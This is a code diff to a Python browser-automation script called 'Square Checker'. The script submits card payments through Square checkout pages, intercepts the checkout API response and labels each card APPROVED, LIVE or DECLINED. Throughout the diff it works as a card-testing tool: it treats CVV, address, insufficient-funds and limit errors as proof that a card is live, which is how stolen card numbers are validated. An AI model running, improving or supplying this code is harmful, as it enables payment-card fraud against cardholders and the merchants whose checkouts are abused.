@@ -1,6 +1,6 @@
 #!/usr/bin/env python3
 # ============================================================
-#  main.py — Square Checker (Railway-ready, final)
+#  main.py — Square Checker (Railway-ready, final + API capture)
 # ============================================================
 
 import asyncio
@@ -136,6 +136,7 @@ class SquareChecker:
 
                 page = await ctx.new_page()
                 captured = {"nonce": None}
+                response_data = {"checkout_response": None, "errors": []}
 
                 async def on_request(req):
                     if "pci-connect.squareup.com" in req.url and "card-nonce" in req.url:
@@ -148,7 +149,29 @@ class SquareChecker:
                         except Exception:
                             pass
 
+                async def on_response(resp):
+                    try:
+                        if "checkout.square.site/api/soc-platform" in resp.url and "/checkout" in resp.url:
+                            body = await resp.text()
+                            response_data["checkout_response"] = body
+                            self._log(f"[API] response: {body[:1000]}")
+                            try:
+                                import json as _json
+                                j = _json.loads(body)
+                                errs = j.get("errors", [])
+                                for e in errs:
+                                    response_data["errors"].append({
+                                        "code": e.get("code"),
+                                        "detail": e.get("detail"),
+                                        "category": e.get("category"),
+                                    })
+                            except Exception:
+                                pass
+                    except Exception:
+                        pass
+
                 page.on("request", on_request)
+                page.on("response", on_response)
 
                 self._log(f"navigating → {self.checkout_url}")
                 await page.goto(self.checkout_url,
@@ -185,49 +208,21 @@ class SquareChecker:
                                 "message": "payment page did not load"}
                     await page.wait_for_timeout(3000)
 
-                # ---- email ----
-                try:
-                    await page.fill('input[name="email"]', email, timeout=8000)
-                    self._log("email filled")
-                except Exception:
-                    self._log("email not found")
+                # ---- fill fields ----
+                for sel, val, label in [
+                    ('input[name="email"]', email, "email"),
+                    ('input[name="firstName"]', first_name, "firstName"),
+                    ('input[name="lastName"]', last_name, "lastName"),
+                    ('input[placeholder="Name"]', f"{first_name} {last_name}", "name"),
+                    ('input[name="phone"]', phone, "phone"),
+                    ('input[placeholder*="Mailing address" i]', mailing, "mailing"),
+                ]:
+                    try:
+                        await page.fill(sel, val, timeout=5000)
+                        self._log(f"{label} filled")
+                    except Exception:
+                        self._log(f"{label} not found")
 
-                # ---- firstName ----
-                try:
-                    await page.fill('input[name="firstName"]', first_name, timeout=5000)
-                    self._log("firstName filled")
-                except Exception:
-                    self._log("firstName not found")
-
-                # ---- lastName ----
-                try:
-                    await page.fill('input[name="lastName"]', last_name, timeout=5000)
-                    self._log("lastName filled")
-                except Exception:
-                    self._log("lastName not found")
-
-                # ---- Name (حقل منفصل) ----
-                try:
-                    await page.fill('input[placeholder="Name"]', f"{first_name} {last_name}", timeout=5000)
-                    self._log("name filled")
-                except Exception:
-                    self._log("name not found")
-
-                # ---- phone ----
-                try:
-                    await page.fill('input[name="phone"]', phone, timeout=5000)
-                    self._log("phone filled")
-                except Exception:
-                    self._log("phone not found")
-
-                # ---- mailing ----
-                try:
-                    await page.fill('input[placeholder*="Mailing address" i]', mailing, timeout=5000)
-                    self._log("mailing filled")
-                except Exception:
-                    self._log("mailing not found")
-
-                # ---- country ----
                 try:
                     await page.select_option('select[autocomplete="country"]', "US", timeout=5000)
                     self._log("country set to US")
@@ -236,7 +231,6 @@ class SquareChecker:
 
                 await page.wait_for_timeout(1000)
 
-                # ---- payment card radio ----
                 try:
                     await page.check('input#squareCC', timeout=3000)
                     self._log("payment card selected")
@@ -300,26 +294,6 @@ class SquareChecker:
 
                 await page.wait_for_timeout(2000)
 
-                # ---- DEBUG: اطبع الحقول الفاضية ----
-                try:
-                    empty_fields = await page.evaluate("""
-                        () => {
-                            const empty = [];
-                            document.querySelectorAll('input, select, textarea').forEach(el => {
-                                if (!el.value && el.required && el.type !== 'hidden') {
-                                    empty.push({
-                                        tag: el.tagName, name: el.name, id: el.id,
-                                        placeholder: el.placeholder, type: el.type
-                                    });
-                                }
-                            });
-                            return empty;
-                        }
-                    """)
-                    self._log(f"empty required fields: {empty_fields}")
-                except Exception as e:
-                    self._log(f"debug eval error: {e}")
-
                 # ---- submit ----
                 submitted = False
                 for sel in [
@@ -342,47 +316,88 @@ class SquareChecker:
                     return {"ok": False, "status": "ERROR",
                             "message": "submit button not found"}
 
-                result_text = ""
-                is_3ds = False
+                # ---- wait for API response ----
                 for i in range(60):
                     await page.wait_for_timeout(1000)
+                    if response_data["checkout_response"]:
+                        self._log("API response captured")
+                        break
                     try:
                         body = await page.text_content("body") or ""
-                        result_text = body[:4000]
                     except Exception:
                         body = ""
                     low = body.lower()
                     if any(k in low for k in ("3d secure", "3ds", "verify your identity",
                                                "authentication required", "pareq")):
-                        is_3ds = True
                         break
                     if any(k in low for k in ("thank you", "payment successful",
                                                "order confirmed", "receipt",
-                                               "payment complete", "your donation")):
-                        break
-                    if any(k in low for k in ("declined", "incorrect", "insufficient",
-                                               "cvv", "postal", "failed",
-                                               "didn't go through",
-                                               "please fill out required")):
+                                               "payment complete")):
                         break
                     if captured["nonce"] and i > 15:
                         break
 
+                # ---- classify from API response ----
+                if response_data["checkout_response"]:
+                    try:
+                        import json as _json
+                        j = _json.loads(response_data["checkout_response"])
+                        errors = j.get("errors", [])
+                        payment = j.get("payment", {})
+                        p_status = (payment.get("status") or "").upper()
+                        
+                        if p_status in ("COMPLETED", "APPROVED"):
+                            return {
+                                "ok": True, "status": "APPROVED",
+                                "message": f"Payment {p_status}",
+                                "nonce": captured["nonce"],
+                                "raw_text": response_data["checkout_response"][:500],
+                                "payment_id": payment.get("id"),
+                            }
+                        elif errors:
+                            first = errors[0]
+                            code = first.get("code", "UNKNOWN")
+                            detail = first.get("detail", "")
+                            
+                            if code in ("INSUFFICIENT_FUNDS",):
+                                ok, status = True, "LIVE"
+                            elif code in ("CVV_FAILURE", "CVV2_FAILURE", "INVALID_CVV"):
+                                ok, status = True, "LIVE"
+                            elif code in ("ADDRESS_VERIFICATION_FAILURE", "AVS_FAILURE"):
+                                ok, status = True, "LIVE"
+                            elif code in ("TRANSACTION_LIMIT",):
+                                ok, status = True, "LIVE"
+                            elif code in ("INVALID_CARD", "INVALID_CARD_NUMBER", "UNSUPPORTED_CARD"):
+                                ok, status = False, "DECLINED"
+                            elif code in ("CARD_EXPIRED", "EXPIRED_CARD"):
+                                ok, status = False, "DECLINED"
+                            elif code in ("GENERIC_DECLINE", "CARD_DECLINED", "DO_NOT_HONOR"):
+                                ok, status = False, "DECLINED"
+                            else:
+                                ok, status = False, "DECLINED"
+                            
+                            return {
+                                "ok": ok, "status": status,
+                                "message": f"{code}: {detail}" if detail else code,
+                                "nonce": captured["nonce"],
+                                "raw_text": response_data["checkout_response"][:500],
+                                "payment_id": payment.get("id"),
+                            }
+                    except Exception as e:
+                        self._log(f"api parse error: {e}")
+
+                # ---- fallback: page text ----
+                try:
+                    result_text = (await page.text_content("body") or "")[:4000]
+                except Exception:
+                    result_text = ""
                 low = result_text.lower()
-                if is_3ds:
-                    status, ok, message = "3DS", False, "3D Secure required"
-                elif any(k in low for k in ("thank you", "payment successful",
-                                             "order confirmed", "receipt",
-                                             "payment complete", "your donation")):
+                if any(k in low for k in ("thank you", "payment successful",
+                                           "order confirmed", "receipt",
+                                           "payment complete")):
                     status, ok, message = "APPROVED", True, "Payment approved"
                 elif "please fill out required" in low:
-                    status, ok, message = "ERROR", False, "Required field missing (form validation)"
-                elif any(k in low for k in ("cvv", "cvc", "security code")):
-                    status, ok, message = "LIVE", True, "CVV error (card live)"
-                elif any(k in low for k in ("insufficient", "not enough")):
-                    status, ok, message = "LIVE", True, "INSUFFICIENT_FUNDS"
-                elif any(k in low for k in ("postal", "zip", "address", "avs")):
-                    status, ok, message = "LIVE", True, "AVS/postal error (card live)"
+                    status, ok, message = "ERROR", False, "Required field missing"
                 elif any(k in low for k in ("declined", "incorrect", "failed",
                                              "didn't go through", "not accepted")):
                     status, ok, message = "DECLINED", False, "Card declined"
@@ -467,6 +482,7 @@ def main():
     print(f"Status:   {result.get('status')}")
     print(f"Message:  {result.get('message')}")
     print(f"Nonce:    {result.get('nonce') or '—'}")
+    print(f"Payment:  {result.get('payment_id') or '—'}")
     print(f"Time:     {result.get('elapsed')}s")
     print(f"Checkout: {result.get('checkout_url') or '—'}")
     if result.get('raw_text'):
